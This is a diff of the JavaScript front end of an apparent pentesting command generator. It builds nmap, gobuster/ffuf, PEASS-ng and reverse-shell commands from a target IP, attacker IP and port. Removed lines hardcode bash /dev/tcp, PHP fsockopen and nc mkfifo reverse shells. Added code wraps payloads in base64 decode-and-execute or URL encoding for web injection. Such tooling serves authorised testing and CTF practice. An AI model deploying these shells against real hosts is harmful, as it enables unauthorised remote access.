@@ -1,12 +1,20 @@
 document.addEventListener("DOMContentLoaded", () => {
-  // --- CONFIGURACIÓN GLOBAL EN LOCALSTORAGE ---
+  "use strict";
+
+  // ===========================================================================
+  // CONFIGURACIÓN GLOBAL (localStorage)
+  // ===========================================================================
+  const CFG_DEFAULTS = {
+    lhost: '',                 // tu IP (atacante)
+    rhost: '',                 // IP objetivo
+    lport: '4444',
+    wordlist: '/usr/share/wordlists/dirb/common.txt'
+  };
+
   function getGlobalConfig() {
-    return JSON.parse(localStorage.getItem('0xflag_config')) || {
-      lhost: '',
-      rhost: '',
-      lport: '4444',
-      wordlist: '/usr/share/wordlists/dirb/common.txt'
-    };
+    let saved = {};
+    try { saved = JSON.parse(localStorage.getItem('0xflag_config')) || {}; } catch (e) { saved = {}; }
+    return Object.assign({}, CFG_DEFAULTS, saved);
   }
 
   function saveGlobalConfig(config) {
@@ -15,24 +23,39 @@ document.addEventListener("DOMContentLoaded", () => {
 
   const globalConfig = getGlobalConfig();
 
-  // --- REGISTRO DE HISTORIAL LOCAL ---
+  // Escapa texto antes de meterlo en innerHTML (historial, etc.)
+  function escapeHtml(str) {
+    return String(str == null ? '' : str)
+      .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;')
+      .replace(/"/g, '&quot;').replace(/'/g, '&#39;');
+  }
+
+  // Rellena una plantilla sustituyendo {ip}, {port}, {url}, {wordlist}...
+  function fillTemplate(tpl, vars) {
+    return String(tpl).replace(/\{(\w+)\}/g, (m, k) => (k in vars ? vars[k] : m));
+  }
+
+  // ===========================================================================
+  // HISTORIAL
+  // ===========================================================================
   function logToHistory(commandText, moduleName = null) {
     if (!commandText) return;
     const cleanCmd = commandText.trim();
-    if (cleanCmd.startsWith("Completa") || cleanCmd.startsWith("Esperando")) return;
+    if (!cleanCmd || cleanCmd.startsWith("Completa") || cleanCmd.startsWith("Esperando")) return;
 
-    // Detectar módulo automáticamente según el título si no se especifica
     if (!moduleName) {
-      const pageTitle = document.title || '';
-      if (pageTitle.includes('Nmap')) moduleName = 'Nmap';
-      else if (pageTitle.includes('Reverse')) moduleName = 'Reverse Shell';
-      else if (pageTitle.includes('TTY')) moduleName = 'TTY Assistant';
-      else if (pageTitle.includes('Discovery')) moduleName = 'Discovery';
-      else if (pageTitle.includes('PEASS')) moduleName = 'PEASS-ng';
+      const t = document.title || '';
+      if (t.includes('Nmap')) moduleName = 'Nmap';
+      else if (t.includes('Reverse')) moduleName = 'Reverse Shell';
+      else if (t.includes('TTY')) moduleName = 'TTY Assistant';
+      else if (t.includes('Discovery')) moduleName = 'Discovery';
+      else if (t.includes('PEASS')) moduleName = 'PEASS-ng';
       else moduleName = 'General';
     }
 
-    let history = JSON.parse(localStorage.getItem('0xflag_history')) || [];
+    let history = [];
+    try { history = JSON.parse(localStorage.getItem('0xflag_history')) || []; } catch (e) { history = []; }
+
     const newEntry = {
       module: moduleName,
       command: cleanCmd,
@@ -47,202 +70,239 @@ document.addEventListener("DOMContentLoaded", () => {
     }
   }
 
-  // --- LÓGICA DE COPIADO ---
-  function copyText(text, btnElement) {
-    if (!text) return;
-
-    const textArea = document.createElement("textarea");
-    textArea.value = text;
-    textArea.style.position = "fixed";
-    textArea.style.left = "-9999px";
-    document.body.appendChild(textArea);
-    textArea.select();
-
-    try {
-      document.execCommand("copy");
-      if (btnElement) {
-        const originalHtml = btnElement.innerHTML;
-        btnElement.classList.add("copiado");
-        btnElement.innerHTML = '✓';
-
-        setTimeout(() => {
-          btnElement.classList.remove("copiado");
-          btnElement.innerHTML = originalHtml;
-        }, 1500);
-      }
-    } catch (err) {
-      console.error("Error al copiar", err);
-    }
-    document.body.removeChild(textArea);
+  // ===========================================================================
+  // COPIAR AL PORTAPAPELES (API moderna + reserva execCommand)
+  // ===========================================================================
+  function flashCopied(btn) {
+    if (!btn) return;
+    const original = btn.innerHTML;
+    btn.classList.add("copiado");
+    btn.innerHTML = '<i class="bi bi-check-lg"></i> Copiado';
+    setTimeout(() => { btn.classList.remove("copiado"); btn.innerHTML = original; }, 1500);
   }
 
+  function legacyCopy(text) {
+    const ta = document.createElement("textarea");
+    ta.value = text;
+    ta.style.position = "fixed";
+    ta.style.left = "-9999px";
+    document.body.appendChild(ta);
+    ta.select();
+    let ok = false;
+    try { ok = document.execCommand("copy"); } catch (e) { ok = false; }
+    document.body.removeChild(ta);
+    return ok;
+  }
+
+  function copyText(text, btnElement) {
+    if (!text) return;
+    if (navigator.clipboard && window.isSecureContext) {
+      navigator.clipboard.writeText(text).then(
+        () => flashCopied(btnElement),
+        () => { if (legacyCopy(text)) flashCopied(btnElement); }
+      );
+    } else {
+      if (legacyCopy(text)) flashCopied(btnElement);
+    }
+  }
+
+  // Botones de copia declarativos (data-target apunta al id del campo/div)
   document.querySelectorAll(".btn-copy").forEach(btn => {
     btn.addEventListener("click", () => {
       const targetId = btn.getAttribute("data-target");
-      if (!targetId) return;
-
-      const targetEl = document.getElementById(targetId);
-      if (!targetEl) return;
-
-      let textToCopy = (targetEl.tagName === 'INPUT' || targetEl.tagName === 'TEXTAREA') 
-        ? targetEl.value 
-        : targetEl.innerText;
-
-      copyText(textToCopy, btn);
-      logToHistory(textToCopy);
+      const el = targetId && document.getElementById(targetId);
+      if (!el) return;
+      const text = (el.tagName === 'INPUT' || el.tagName === 'TEXTAREA') ? el.value : el.innerText;
+      copyText(text, btn);
+      logToHistory(text);
     });
   });
 
-  // --- RENDERIZADO Y LIMPIEZA DEL HISTORIAL (history.html) ---
+  // ===========================================================================
+  // HISTORIAL (history.html): render, búsqueda, filtro y limpieza
+  // ===========================================================================
   const historyTableBody = document.getElementById('history-table-body');
-  const btnClearHistory = document.getElementById('btn-clear-history');
-
   if (historyTableBody) {
-    function renderHistoryTable() {
-      let history = JSON.parse(localStorage.getItem('0xflag_history')) || [];
-      historyTableBody.innerHTML = '';
+    const searchInput = document.getElementById('history-search');
+    const moduleFilter = document.getElementById('history-filter');
+    const btnClearHistory = document.getElementById('btn-clear-history');
 
-      if (history.length === 0) {
-        historyTableBody.innerHTML = `
-          <tr>
-            <td colspan="4" class="text-center py-4 text-white-50">No hay comandos registrados aún.</td>
-          </tr>`;
+    function readHistory() {
+      try { return JSON.parse(localStorage.getItem('0xflag_history')) || []; } catch (e) { return []; }
+    }
+
+    function fillModuleFilter(history) {
+      if (!moduleFilter) return;
+      const current = moduleFilter.value;
+      const modules = Array.from(new Set(history.map(h => h.module || 'General'))).sort();
+      moduleFilter.innerHTML = '<option value="">Todos los módulos</option>' +
+        modules.map(m => `<option value="${escapeHtml(m)}">${escapeHtml(m)}</option>`).join('');
+      if (modules.includes(current)) moduleFilter.value = current;
+    }
+
+    function renderHistoryTable() {
+      const history = readHistory();
+      const q = (searchInput && searchInput.value.trim().toLowerCase()) || '';
+      const mod = (moduleFilter && moduleFilter.value) || '';
+      const rows = history.filter(h =>
+        (!mod || (h.module || 'General') === mod) &&
+        (!q || (h.command || '').toLowerCase().includes(q))
+      );
+
+      historyTableBody.innerHTML = '';
+      if (rows.length === 0) {
+        const msg = history.length === 0 ? 'No hay comandos registrados aún.' : 'Ningún comando coincide con el filtro.';
+        historyTableBody.innerHTML = `<tr><td colspan="4" class="text-center py-4 text-white-50">${msg}</td></tr>`;
         return;
       }
 
-      const fragment = document.createDocumentFragment();
-
-      history.forEach((item) => {
+      const frag = document.createDocumentFragment();
+      rows.forEach(item => {
         const tr = document.createElement('tr');
 
         const tdTime = document.createElement('td');
         tdTime.className = 'text-white-50';
-        tdTime.innerText = item.timestamp || '--:--';
+        tdTime.textContent = item.timestamp || '--:--';
 
         const tdModule = document.createElement('td');
-        tdModule.innerHTML = `<span class="badge bg-dark text-success border border-success">${item.module || 'General'}</span>`;
+        const badge = document.createElement('span');
+        badge.className = 'badge bg-dark text-success border border-success';
+        badge.textContent = item.module || 'General';
+        tdModule.appendChild(badge);
 
         const tdCommand = document.createElement('td');
         tdCommand.className = 'text-break font-monospace';
-        tdCommand.innerText = item.command;
+        tdCommand.textContent = item.command;
 
         const tdAction = document.createElement('td');
         tdAction.className = 'text-end';
-
         const copyBtn = document.createElement('button');
         copyBtn.className = 'btn btn-sm btn-outline-success';
         copyBtn.innerHTML = '<i class="bi bi-clipboard"></i>';
         copyBtn.title = 'Copiar comando';
-        copyBtn.onclick = () => copyText(item.command, copyBtn);
-
+        copyBtn.addEventListener('click', () => copyText(item.command, copyBtn));
         tdAction.appendChild(copyBtn);
 
-        tr.appendChild(tdTime);
-        tr.appendChild(tdModule);
-        tr.appendChild(tdCommand);
-        tr.appendChild(tdAction);
-
-        fragment.appendChild(tr);
+        tr.append(tdTime, tdModule, tdCommand, tdAction);
+        frag.appendChild(tr);
       });
-
-      historyTableBody.appendChild(fragment);
+      historyTableBody.appendChild(frag);
     }
 
+    fillModuleFilter(readHistory());
+    renderHistoryTable();
+
+    if (searchInput) searchInput.addEventListener('input', renderHistoryTable);
+    if (moduleFilter) moduleFilter.addEventListener('change', renderHistoryTable);
     if (btnClearHistory) {
       btnClearHistory.addEventListener('click', () => {
-        localStorage.removeItem('0xflag_history');
-        renderHistoryTable();
+        if (!readHistory().length || confirm('¿Vaciar todo el historial de comandos?')) {
+          localStorage.removeItem('0xflag_history');
+          fillModuleFilter([]);
+          renderHistoryTable();
+        }
       });
     }
-
-    renderHistoryTable();
   }
 
-  // --- LÓGICA DE SETTINGS (CONFIGURACIÓN GLOBAL) ---
+  // ===========================================================================
+  // CONFIGURACIÓN (settings.html)
+  // ===========================================================================
   const settingsForm = document.getElementById('settings-form');
-  const setLhost = document.getElementById('set_lhost') || document.getElementById('cfg_lhost') || (settingsForm && document.getElementById('lhost'));
-  const setRhost = document.getElementById('set_rhost') || document.getElementById('cfg_rhost') || document.getElementById('set_target') || (settingsForm && document.getElementById('rhost'));
-  const setLport = document.getElementById('set_lport') || document.getElementById('cfg_lport') || (settingsForm && document.getElementById('lport'));
-  const setWordlist = document.getElementById('set_wordlist') || document.getElementById('cfg_wordlist') || (settingsForm && document.getElementById('wordlist'));
+  if (settingsForm) {
+    const cfgRhost = document.getElementById('cfg_target_ip');
+    const cfgLhost = document.getElementById('cfg_attacker_ip');
+    const cfgLport = document.getElementById('cfg_default_port');
+    const cfgWordlist = document.getElementById('cfg_wordlist');
+    const alertBox = document.getElementById('settings-alert');
+    const btnReset = document.getElementById('btn-reset-settings');
 
-  if (setLhost || setRhost || setLport || setWordlist) {
-    if (setLhost) setLhost.value = globalConfig.lhost || '';
-    if (setRhost) setRhost.value = globalConfig.rhost || '';
-    if (setLport) setLport.value = globalConfig.lport || '4444';
-    if (setWordlist) setWordlist.value = globalConfig.wordlist || '/usr/share/wordlists/dirb/common.txt';
-
-    function saveSettingsFromUI() {
-      const updatedConfig = {
-        lhost: setLhost ? setLhost.value.trim() : globalConfig.lhost,
-        rhost: setRhost ? setRhost.value.trim() : globalConfig.rhost,
-        lport: setLport ? setLport.value.trim() : globalConfig.lport,
-        wordlist: setWordlist ? setWordlist.value.trim() : globalConfig.wordlist
-      };
-      saveGlobalConfig(updatedConfig);
+    function fillForm(cfg) {
+      if (cfgRhost) cfgRhost.value = cfg.rhost || '';
+      if (cfgLhost) cfgLhost.value = cfg.lhost || '';
+      if (cfgLport) cfgLport.value = cfg.lport || '4444';
+      if (cfgWordlist) cfgWordlist.value = cfg.wordlist || CFG_DEFAULTS.wordlist;
     }
 
-    [setLhost, setRhost, setLport, setWordlist].forEach(input => {
-      if (input) {
-        input.addEventListener('input', saveSettingsFromUI);
-        input.addEventListener('change', saveSettingsFromUI);
-      }
+    let alertTimer = null;
+    function showAlert(msg, kind) {
+      if (!alertBox) return;
+      alertBox.textContent = msg;
+      alertBox.classList.remove('d-none', 'alert-success', 'alert-warning');
+      alertBox.classList.add(kind === 'warn' ? 'alert-warning' : 'alert-success');
+      clearTimeout(alertTimer);
+      alertTimer = setTimeout(() => alertBox.classList.add('d-none'), 2500);
+    }
+
+    fillForm(globalConfig);
+
+    settingsForm.addEventListener('submit', (e) => {
+      e.preventDefault();
+      saveGlobalConfig({
+        rhost: cfgRhost ? cfgRhost.value.trim() : globalConfig.rhost,
+        lhost: cfgLhost ? cfgLhost.value.trim() : globalConfig.lhost,
+        lport: cfgLport ? cfgLport.value.trim() : globalConfig.lport,
+        wordlist: cfgWordlist ? cfgWordlist.value.trim() : globalConfig.wordlist
+      });
+      showAlert('✓ Configuración guardada en este navegador.', 'ok');
     });
 
-    if (settingsForm) {
-      settingsForm.addEventListener('submit', (e) => {
-        e.preventDefault();
-        saveSettingsFromUI();
+    if (btnReset) {
+      btnReset.addEventListener('click', () => {
+        if (!confirm('¿Restablecer la configuración a los valores por defecto?')) return;
+        saveGlobalConfig(Object.assign({}, CFG_DEFAULTS));
+        fillForm(CFG_DEFAULTS);
+        showAlert('Configuración restablecida.', 'warn');
       });
     }
   }
 
-  // --- LÓGICA DE NMAP ---
+  // ===========================================================================
+  // NMAP
+  // ===========================================================================
   const nmapIpInput = document.getElementById('nmap_ip');
   const nmapSelect = document.getElementById('nmap_type');
-
   if (nmapIpInput && nmapSelect && window.nmapDataDB) {
-    const nmapContainer = document.getElementById('nmap-output-container');
-    const nmapOutput = document.getElementById('nmap-output-text');
+    const container = document.getElementById('nmap-output-container');
+    const output = document.getElementById('nmap-output-text');
 
-    if (!nmapIpInput.value && globalConfig.rhost) {
-      nmapIpInput.value = globalConfig.rhost;
-    }
+    if (!nmapIpInput.value && globalConfig.rhost) nmapIpInput.value = globalConfig.rhost;
 
-    function updateNmapCommand() {
-      const scanKey = nmapSelect.value;
-      let ip = nmapIpInput.value.trim() || "{target_ip}";
-
-      if (!scanKey) {
-        if (nmapContainer) nmapContainer.style.display = 'none';
-        return;
-      }
-
-      const rawCommand = window.nmapDataDB[scanKey];
-      if (rawCommand && nmapContainer && nmapOutput) {
-        nmapContainer.style.display = 'block';
-        nmapOutput.value = rawCommand.replace('{ip}', ip);
+    function updateNmap() {
+      const key = nmapSelect.value;
+      const ip = nmapIpInput.value.trim() || "{target_ip}";
+      const tpl = window.nmapDataDB[key];
+      if (!key || !tpl) { if (container) container.style.display = 'none'; return; }
+      if (container && output) {
+        container.style.display = 'block';
+        output.value = fillTemplate(tpl, { ip });
       }
     }
 
-    nmapSelect.addEventListener('change', updateNmapCommand);
-    nmapIpInput.addEventListener('input', updateNmapCommand);
-    updateNmapCommand();
+    nmapSelect.addEventListener('change', updateNmap);
+    nmapIpInput.addEventListener('input', updateNmap);
+    updateNmap();
   }
 
-  // --- LÓGICA DE REVERSE SHELL ---
+  // ===========================================================================
+  // REVERSE SHELL
+  // ===========================================================================
   const rsHost = document.getElementById("lhost");
-  if (rsHost) {
+  if (rsHost && window.reverseShellsDB) {
     const rsPort = document.getElementById("lport");
     const rsOutput = document.getElementById("output");
     const rsListener = document.getElementById("listener");
     const rsUrlEncode = document.getElementById("urlencode");
+    const rsBase64 = document.getElementById("base64");
     const rsCards = document.querySelectorAll(".shell-card");
 
-    if (!rsHost.value && globalConfig.lhost) {
-      rsHost.value = globalConfig.lhost;
-    }
-    if (rsPort && (!rsPort.value || rsPort.value === '4444') && globalConfig.lport) {
-      rsPort.value = globalConfig.lport;
+    if (!rsHost.value && globalConfig.lhost) rsHost.value = globalConfig.lhost;
+    if (rsPort && (!rsPort.value || rsPort.value === '4444') && globalConfig.lport) rsPort.value = globalConfig.lport;
+
+    function activeShellKey() {
+      const checked = document.querySelector(".shell-card.active input") ||
+                      document.querySelector("input[name='shell_type']:checked");
+      return (checked && checked.value) || 'bash';
     }
 
     function generateShell() {
@@ -251,35 +311,27 @@ document.addEventListener("DOMContentLoaded", () => {
         if (rsListener) rsListener.innerText = "nc -lvnp <PUERTO>";
         return;
       }
+      const ip = rsHost.value.trim();
+      const port = rsPort.value.trim();
+      const shell = window.reverseShellsDB[activeShellKey()] || window.reverseShellsDB.bash;
 
-      let ip = rsHost.value.trim();
-      let p = rsPort.value.trim();
+      let command = fillTemplate(shell.payload, { ip, port });
+      const listener = fillTemplate(shell.listener || "nc -lvnp {port}", { ip, port });
 
-      if (rsUrlEncode && rsUrlEncode.checked) {
-        ip = encodeURIComponent(ip);
-        p = encodeURIComponent(p);
+      // Base64 (útil para `echo ... | base64 -d | bash`). Se aplica al comando completo.
+      if (rsBase64 && rsBase64.checked) {
+        try {
+          const b64 = btoa(unescape(encodeURIComponent(command)));
+          command = `echo ${b64} | base64 -d | bash`;
+        } catch (e) { /* si falla, se deja el comando tal cual */ }
       }
-
-      const activeCard = document.querySelector(".shell-card.active input");
-      const type = activeCard ? activeCard.value : 'bash';
-
-      let command = "";
-      switch (type) {
-        case 'bash':
-          command = `bash -i >& /dev/tcp/${ip}/${p} 0>&1`;
-          break;
-        case 'php':
-          command = `php -r '$sock=fsockopen("${ip}",${p});exec("/bin/sh -i <&3 >&3 2>&3");'`;
-          break;
-        case 'nc':
-          command = `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${p} >/tmp/f`;
-          break;
-        default:
-          command = `bash -i >& /dev/tcp/${ip}/${p} 0>&1`;
+      // URL-encode sobre el comando completo (para meterlo en una URL/parámetro web).
+      if (rsUrlEncode && rsUrlEncode.checked) {
+        command = encodeURIComponent(command);
       }
 
       if (rsOutput) rsOutput.innerText = command;
-      if (rsListener) rsListener.innerText = `nc -lvnp ${rsPort.value}`;
+      if (rsListener) rsListener.innerText = listener;
     }
 
     rsCards.forEach(card => {
@@ -292,7 +344,7 @@ document.addEventListener("DOMContentLoaded", () => {
       });
     });
 
-    [rsHost, rsPort, rsUrlEncode].forEach(el => {
+    [rsHost, rsPort, rsUrlEncode, rsBase64].forEach(el => {
       if (el) {
         el.addEventListener("input", generateShell);
         el.addEventListener("change", generateShell);
@@ -302,143 +354,128 @@ document.addEventListener("DOMContentLoaded", () => {
     generateShell();
   }
 
-  // --- LÓGICA DE TTY ---
-  const ttySelect = document.getElementById('tty_select');
-  if (ttySelect && window.ttyDataDB) {
-    const dom = {
-      container: document.getElementById('tty-output-container'),
-      title: document.getElementById('tty-title-display'),
-      desc: document.getElementById('tty-desc-display'),
-      list: document.getElementById('tty-commands-list'),
-      notesBox: document.getElementById('tty-notes-box'),
-      notesText: document.getElementById('tty-notes-text')
-    };
-
-    ttySelect.addEventListener('change', function() {
-      const key = this.value;
-      const data = window.ttyDataDB[key];
-
-      if (!key || !data) {
-        if (dom.container) dom.container.style.display = 'none';
-        return;
-      }
-
-      if (dom.container) dom.container.style.display = 'block';
-      if (dom.title) dom.title.innerText = "> " + data.name;
-      if (dom.desc) dom.desc.innerText = data.description || "TTY Upgrade";
-      if (dom.list) dom.list.innerHTML = '';
-
-      if (Array.isArray(data.commands) && dom.list) {
-        const fragment = document.createDocumentFragment();
-
-        data.commands.forEach((cmd, index) => {
-          const row = document.createElement('div');
-          row.className = "terminal-row d-flex align-items-center mb-2";
-
-          const num = document.createElement('span');
-          num.className = "me-3 select-none text-muted";
-          num.innerText = `${index + 1}.`;
-
-          const input = document.createElement('input');
-          input.type = "text";
-          input.className = "form-control terminal-input";
-          input.value = cmd;
-          input.readOnly = true;
-
-          const btn = document.createElement('button');
-          btn.className = "btn-copy ms-2";
-          btn.title = "Copiar línea";
-          btn.innerHTML = '📋';
-
-          btn.onclick = () => {
-            copyText(cmd, btn);
-            logToHistory(cmd, 'TTY Assistant');
-          };
-
-          row.appendChild(num);
-          row.appendChild(input);
-          row.appendChild(btn);
-          fragment.appendChild(row);
-        });
-
-        dom.list.appendChild(fragment);
-      }
-
-      if (data.notes && dom.notesBox && dom.notesText) {
-        dom.notesBox.style.display = 'block';
-        dom.notesText.innerText = data.notes;
-      } else if (dom.notesBox) {
-        dom.notesBox.style.display = 'none';
-      }
-    });
-  }
-
-  // --- LÓGICA DE DISCOVERY ---
+  // ===========================================================================
+  // DISCOVERY
+  // ===========================================================================
   const discoUrl = document.getElementById("disco_url");
   if (discoUrl && window.discoveryToolsDB) {
     const discoWordlist = document.getElementById("disco_wordlist");
     const discoExt = document.getElementById("disco_extensions");
     const discoTool = document.getElementById("disco_tool");
-    const discoContainer = document.getElementById("disco-output-container");
-    const discoText = document.getElementById("disco-output-text");
+    const container = document.getElementById("disco-output-container");
+    const output = document.getElementById("disco-output-text");
 
-    if (!discoUrl.value && globalConfig.rhost) {
-      discoUrl.value = globalConfig.rhost;
-    }
-    if (discoWordlist && globalConfig.wordlist) {
-      discoWordlist.value = globalConfig.wordlist;
+    if (!discoUrl.value && globalConfig.rhost) discoUrl.value = globalConfig.rhost;
+    if (discoWordlist && globalConfig.wordlist) discoWordlist.value = globalConfig.wordlist;
+
+    // Lista de extensiones -> "php,txt" (sin punto) o ".php,.txt" (con punto)
+    function splitExt(raw, withDot) {
+      return raw.split(',').map(e => e.trim().replace(/^\./, '')).filter(Boolean)
+        .map(e => withDot ? '.' + e : e).join(',');
     }
 
-    function updateDiscoveryCommand() {
+    function updateDiscovery() {
       let url = discoUrl.value.trim();
-      const wordlist = (discoWordlist && discoWordlist.value.trim()) || "/usr/share/wordlists/dirb/common.txt";
-      let extensions = discoExt ? discoExt.value.trim() : "";
-      const toolKey = discoTool ? discoTool.value : "gobuster";
+      const wordlist = (discoWordlist && discoWordlist.value.trim()) || CFG_DEFAULTS.wordlist;
+      const extensions = discoExt ? discoExt.value.trim() : "";
+      const toolKey = (discoTool && discoTool.value) || "gobuster";
 
-      if (!url) {
-        if (discoContainer) discoContainer.style.display = "none";
-        return;
-      }
+      if (!url) { if (container) container.style.display = "none"; return; }
+      // Si no hay esquema, se asume http:// (gobuster/ffuf lo necesitan).
+      if (!/^https?:\/\//i.test(url) && !url.includes('FUZZ')) url = 'http://' + url;
 
-      let rawCommand = window.discoveryToolsDB[toolKey];
-      if (!rawCommand) return;
+      const tpl = window.discoveryToolsDB[toolKey];
+      if (!tpl) return;
 
       let extString = "";
       if (toolKey === 'ffuf') {
-        if (!url.includes("FUZZ")) {
-          url = url.endsWith("/") ? `${url}FUZZ` : `${url}/FUZZ`;
-        }
-        if (extensions) {
-          const extArray = extensions.split(',').map(e => e.trim().startsWith('.') ? e.trim() : `.${e.trim()}`);
-          extString = `-e ${extArray.join(',')}`;
-        }
-      } else if (toolKey === 'gobuster' || toolKey === 'dirsearch') {
-        if (extensions) {
-          const cleanExt = extensions.replace(/\./g, '');
-          extString = `-x ${cleanExt}`;
-        }
+        if (!url.includes("FUZZ")) url = url.endsWith("/") ? `${url}FUZZ` : `${url}/FUZZ`;
+        if (extensions) extString = `-e ${splitExt(extensions, true)}`;
+      } else if (toolKey === 'gobuster') {
+        if (extensions) extString = `-x ${splitExt(extensions, false)}`;   // gobuster: -x sin punto
+      } else if (toolKey === 'dirsearch') {
+        if (extensions) extString = `-e ${splitExt(extensions, false)}`;   // dirsearch: -e (no -x, que excluye estados)
       }
 
-      let finalCommand = rawCommand
-        .replace('{url}', url)
-        .replace('{wordlist}', wordlist)
-        .replace('{extensions}', extString);
-
-      finalCommand = finalCommand.replace(/\s+/g, ' ').trim();
-
-      if (discoContainer && discoText) {
-        discoContainer.style.display = "block";
-        discoText.innerText = finalCommand;
+      let cmd = fillTemplate(tpl, { url, wordlist, extensions: extString }).replace(/\s+/g, ' ').trim();
+      if (container && output) {
+        container.style.display = "block";
+        output.innerText = cmd;
       }
     }
 
     [discoUrl, discoWordlist, discoExt, discoTool].forEach(el => {
       if (el) {
-        el.addEventListener("input", updateDiscoveryCommand);
-        el.addEventListener("change", updateDiscoveryCommand);
+        el.addEventListener("input", updateDiscovery);
+        el.addEventListener("change", updateDiscovery);
       }
     });
 
-    updateDiscoveryCommand();
+    updateDiscovery();
+  }
+
+  // ===========================================================================
+  // PEASS-ng
+  // ===========================================================================
+  const peassOs = document.getElementById('peass_os');
+  if (peassOs && window.peassDB) {
+    const peassIp = document.getElementById('peass_ip');
+    const peassPort = document.getElementById('peass_port');
+    const srvCmd = document.getElementById('peass_srv_cmd');
+    const execList = document.getElementById('peass-exec-list');
+
+    if (peassIp && !peassIp.value && globalConfig.lhost) peassIp.value = globalConfig.lhost;
+
+    function updatePeass() {
+      const ip = (peassIp && peassIp.value.trim()) || "{LHOST}";
+      const port = (peassPort && peassPort.value.trim()) || "8000";
+      const data = window.peassDB[peassOs.value] || window.peassDB.linpeas;
+
+      if (srvCmd) srvCmd.value = fillTemplate(data.server, { ip, port });
+
+      if (execList) {
+        execList.innerHTML = '';
+        const frag = document.createDocumentFragment();
+        data.exec.forEach(item => {
+          const cmd = fillTemplate(item.cmd, { ip, port });
+
+          const wrap = document.createElement('div');
+          wrap.className = 'mb-3';
+
+          const label = document.createElement('div');
+          label.className = 'small text-white-50 font-monospace mb-1';
+          label.textContent = '> ' + item.label;
+
+          const group = document.createElement('div');
+          group.className = 'input-group';
+
+          const input = document.createElement('input');
+          input.type = 'text';
+          input.readOnly = true;
+          input.className = 'form-control bg-dark text-success border-secondary font-monospace';
+          input.value = cmd;
+
+          const btn = document.createElement('button');
+          btn.type = 'button';
+          btn.className = 'btn btn-outline-success font-monospace';
+          btn.innerHTML = '<i class="bi bi-clipboard"></i> Copiar';
+          btn.addEventListener('click', () => { copyText(cmd, btn); logToHistory(cmd, 'PEASS-ng'); });
+
+          group.append(input, btn);
+          wrap.append(label, group);
+          frag.appendChild(wrap);
+        });
+        execList.appendChild(frag);
+      }
+    }
+
+    [peassIp, peassPort, peassOs].forEach(el => {
+      if (el) {
+        el.addEventListener('input', updatePeass);
+        el.addEventListener('change', updatePeass);
+      }
+    });
+
+    updatePeass();
   }
 });
